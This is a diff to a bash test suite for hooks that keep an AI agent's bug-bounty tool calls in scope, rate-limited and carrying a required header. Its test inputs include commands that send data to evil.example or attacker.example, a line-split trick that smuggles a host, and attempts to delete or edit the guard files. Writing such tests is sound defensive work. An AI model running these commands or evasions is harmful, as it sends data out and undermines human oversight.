@@ -39,6 +39,32 @@ expect() {
   fi
 }
 
+# guarded <allow|block> <scope-guard|traffic-guard> <tool call as JSON>
+guarded() {
+  local want=$1 guard=$2 json=$3 got=allow run=bash
+  [[ $guard == traffic-guard ]] && run="python3 -I"
+  total=$((total + 1))
+  # shellcheck disable=SC2086
+  CLAUDE_PROJECT_DIR="$fixture" $run "$hooks/$guard" <<<"$json" >/dev/null 2>&1 || got=block
+  if [[ $got != "$want" ]]; then
+    failures=$((failures + 1))
+    printf 'FAIL want=%s got=%s by %s: %s\n' "$want" "$got" "$guard" "$json"
+  fi
+}
+
+# sent <scope-guard|traffic-guard> <tool>: settings.json has to send it the tool
+sent() {
+  local matcher
+  matcher=$(jq -r --arg g "$1" '.hooks.PreToolUse[]
+    | select(any(.hooks[]; .command | contains($g))) | .matcher' "$hooks/../settings.json")
+  total=$((total + 1))
+  # An empty pattern would match everything.
+  if [[ -z $matcher || ! $2 =~ $matcher ]]; then
+    failures=$((failures + 1))
+    printf 'FAIL settings.json does not send %s to %s\n' "$2" "$1"
+  fi
+}
+
 # rate and concurrency
 expect allow - 'nuclei -u https://a.prog.test -t x.yaml -rl 5 -c 5 -etags dos,fuzz'
 expect block - 'nuclei -u https://a.prog.test -t x.yaml'
@@ -262,10 +288,46 @@ expect allow - 'curl -s -oLogin.html https://a.prog.test/login'
 expect allow - 'curl -s -H "X-Level: 1" https://a.prog.test/'
 expect block - 'httpx -l good.txt -rl 5 -t 5 -csp-probe'
 expect block - 'httpx -l good.txt -rl 5 -t 5 -tls-probe'
+# redirects by other spellings
+expect block - 'curl -s --follow https://a.prog.test/x'
+expect block - 'xh --download https://a.prog.test/x'
+expect block - 'http -d https://a.prog.test/x'
+# the folder the shell stands in counts for the rule files
+# from <allow|block> <folder> <command>
+from() {
+  guarded "$1" traffic-guard \
+    "$(jq -n --arg c "$3" --arg d "$fixture/$2" '{tool_name:"Bash",cwd:$d,tool_input:{command:$c}}')"
+}
+from block .claude/hooks 'rm traffic-guard'
+from block .claude 'sed -i s/a/b/ settings.json'
+from block .opencode/plugins 'rm guards.js'
+from allow notes 'rm guards.js'
+# lookups aimed at a "!" host
+expect block - 'dig no.prog.test'
+expect block - 'whois no.prog.test'
+expect block - 'subfinder -d no.prog.test'
+expect allow - 'dig a.prog.test'
+# a split word is joined as the shell joins it
+expect block - $'curl -s https://a.prog.test\\\n.evil.example/x'
+# curl's data options hide nothing from another command's check
+expect block - 'curl -s https://a.prog.test/; python3 x.py --data https://evil.example/'
+expect block - $'curl -s https://a.prog.test/\npython3 x.py --json https://evil.example/'
+expect allow - "curl -s https://a.prog.test/ -d 'a=1&u=https://x.callback.example/' | python3 -m json.tool"
+expect allow - "curl -s https://a.prog.test/ --form 'u=https://attacker.example/'"
+expect block - 'http --form https://evil.example/ a=1'
+expect block - 'xh --form https://evil.example/ a=1'
 # the header that program.md requires
-cp "$hooks/../../program.md" "$fixture/program.md" 2>/dev/null ||
-  printf 'Required header:\n' >"$fixture/program.md"
+printf '<!-- as the blank template -->\nRequired header:\nEmail alias for test accounts:\n' \
+  >"$fixture/program.md"
 expect allow - 'curl -s https://a.prog.test/'
+# ... in a form the guard does not read, it stops rather than go without
+for text in 'Required header:\n- X-Bounty: h1-me\n' 'Required headers: X-Bounty: h1-me\n' \
+  'Required header or email alias for test accounts: X-Bounty: h1-me\n' \
+  'Required header:\n\n- BugBounty: h1-me\n'; do
+  # shellcheck disable=SC2059
+  printf "$text" >"$fixture/program.md"
+  expect block - 'curl -s https://a.prog.test/'
+done
 printf 'Required header: none\n' >"$fixture/program.md"
 expect allow - 'curl -s https://a.prog.test/'
 printf 'Required header: `X-Bounty: h1-me`\n' >"$fixture/program.md"
@@ -296,15 +358,8 @@ expect block - 'curl -s https://a.prog.test/'
 # ... and Burp's MCP tools, whose requests pass no proxy rule
 # burp <allow|block> <tool> <tool_input without the target>
 burp() {
-  local want=$1 tool=$2 input=$3 got=allow
-  total=$((total + 1))
-  json=$(jq -n --arg t "mcp__burp__$tool" --argjson i "$input" \
-    '{tool_name:$t,tool_input:($i + {targetHostname:"a.prog.test",targetPort:443,usesHttps:true})}')
-  CLAUDE_PROJECT_DIR="$fixture" python3 -I "$hooks/traffic-guard" <<<"$json" >/dev/null 2>&1 || got=block
-  if [[ $got != "$want" ]]; then
-    failures=$((failures + 1))
-    printf 'FAIL want=%s got=%s: %s %s\n' "$want" "$got" "$tool" "$input"
-  fi
+  guarded "$1" traffic-guard "$(jq -n --arg t "mcp__burp__$2" --argjson i "$3" \
+    '{tool_name:$t,tool_input:($i + {targetHostname:"a.prog.test",targetPort:443,usesHttps:true})}')"
 }
 # raw <head> [body]: the input of an HTTP/1.1 tool
 raw() { jq -n --arg h "$1" --arg b "${2-}" '{content:("GET / HTTP/1.1\r\nHost: a.prog.test\r\n" + $h + "\r\n" + $b)}'; }
@@ -324,19 +379,31 @@ for tool in send_http2_request create_repeater_tab_http2; do
   burp block "$tool" '{"pseudoHeaders":{"X-Bounty":"h1-me"},"headers":{},"requestBody":"X-Bounty: h1-me"}'
 done
 burp block send_something_new '{}'
+# ... and tools that fetch around Burp, so no rule adds the header for them
+# fetch <allow|block> <tool> <url>
+fetch() {
+  guarded "$1" traffic-guard \
+    "$(jq -n --arg t "$2" --arg u "$3" '{tool_name:$t,tool_input:{url:$u}}')"
+}
+unproxied=(WebFetch mcp__claude_ai_Firecrawl__firecrawl_scrape mcp__claude-in-chrome__navigate
+  mcp__playwright__browser_navigate)
+for tool in "${unproxied[@]}"; do
+  fetch block "$tool" https://a.prog.test/x
+  fetch block "$tool" a.prog.test/x
+  fetch allow "$tool" https://github.com/x/y
+done
+fetch allow mcp__firefox__navigate_page https://a.prog.test/x
+guarded block traffic-guard \
+  '{"tool_name":"mcp__claude_ai_Firecrawl__crawl","tool_input":{"domain":"a.prog.test"}}'
 printf 'Required header: none\n' >"$fixture/program.md"
 burp allow send_http1_request "$(raw '')"
+fetch allow WebFetch https://a.prog.test/x
 rm "$fixture/program.md"
 burp allow send_http1_request "$(raw '')"
 
-traffic_matcher=$(jq -r '.hooks.PreToolUse[] | select(.hooks[].command | contains("traffic-guard")) | .matcher' \
-  "$hooks/../settings.json")
-for tool in Bash Monitor mcp__burp__send_http1_request mcp__burp__create_repeater_tab_http2; do
-  total=$((total + 1))
-  if [[ -z $traffic_matcher || ! $tool =~ $traffic_matcher ]]; then
-    failures=$((failures + 1))
-    printf 'FAIL settings.json does not send %s to traffic-guard\n' "$tool"
-  fi
+for tool in Bash Monitor mcp__burp__send_http1_request mcp__burp__create_repeater_tab_http2 \
+  "${unproxied[@]}"; do
+  sent traffic-guard "$tool"
 done
 
 # every tool traffic-guard rates or refuses, scope-guard checks too
@@ -353,17 +420,8 @@ done
 
 # Browser calls: "!" hosts are blocked in every browser, one per test account.
 # The hook setting has to match the server's name too, or the guard never runs.
-matcher=$(jq -r '.hooks.PreToolUse[] | select(.hooks[].command | contains("scope-guard")) | .matcher' \
-  "$hooks/../settings.json")
 browse() {
-  local want=$1 tool=$2 input=$3 got=allow
-  total=$((total + 1))
-  json=$(jq -n --arg t "$tool" --argjson i "$input" '{tool_name:$t,tool_input:$i}')
-  CLAUDE_PROJECT_DIR="$fixture" bash "$hooks/scope-guard" <<<"$json" >/dev/null 2>&1 || got=block
-  if [[ $got != "$want" ]]; then
-    failures=$((failures + 1))
-    printf 'FAIL want=%s got=%s: %s %s\n' "$want" "$got" "$tool" "$input"
-  fi
+  guarded "$1" scope-guard "$(jq -n --arg t "$2" --argjson i "$3" '{tool_name:$t,tool_input:$i}')"
 }
 for server in playwright firefox firefox-b firefox-acct_c chromium chromium-b; do
   browse allow "mcp__${server}__navigate_page" '{"url":"https://a.prog.test/x"}'
@@ -377,12 +435,7 @@ for server in playwright firefox firefox-b firefox-acct_c chromium chromium-b; d
   for url in about:blank 'http://a.prog.test:8443/x?a=(1)&b=<b>#c' https://a.prog.test /path; do
     browse allow "mcp__${server}__navigate_page" "$(jq -n --arg u "$url" '{url:$u}')"
   done
-  total=$((total + 1))
-  # An empty pattern would match everything.
-  if [[ -z $matcher || ! mcp__${server}__navigate_page =~ $matcher ]]; then
-    failures=$((failures + 1))
-    printf 'FAIL settings.json does not send %s to scope-guard\n' "$server"
-  fi
+  sent scope-guard "mcp__${server}__navigate_page"
 done
 
 # Other MCP servers: a "!" host as an address is blocked, in a note it is not.
@@ -391,11 +444,7 @@ for tool in mcp__claude-in-chrome__navigate mcp__claude_ai_Firecrawl__firecrawl_
   browse block "$tool" '{"url":"https://no.prog.test/x"}'
   browse block "$tool" '{"url":"no.prog.test/x"}'
   browse allow "$tool" '{"url":"https://a.prog.test/x"}'
-  total=$((total + 1))
-  if [[ -z $matcher || ! $tool =~ $matcher ]]; then
-    failures=$((failures + 1))
-    printf 'FAIL settings.json does not send %s to scope-guard\n' "$tool"
-  fi
+  sent scope-guard "$tool"
 done
 browse block mcp__some_server__fetch '{"requests":[{"urls":["https://a.prog.test/","https://dev-2.prog.test/"]}]}'
 browse allow mcp__some_server__save_note '{"text":"https://no.prog.test/ is excluded"}'
